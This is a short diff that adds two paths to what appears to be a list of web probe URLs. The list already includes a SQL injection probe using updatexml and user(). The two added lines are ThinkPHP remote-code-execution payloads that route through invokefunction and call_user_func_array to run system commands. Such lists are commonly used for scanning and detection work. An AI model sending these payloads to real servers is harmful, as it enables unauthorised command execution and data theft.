@@ -5,3 +5,5 @@
 /?s=index/index/index
 /index.php?s=captcha
 /index.php?ids[0,updatexml(0,concat(0xa,user()),0)]=1
+/index.php?s=/index/\think\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=php%20-r%20
+/public/index.php?s=/index/\think\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=php%20-r%20
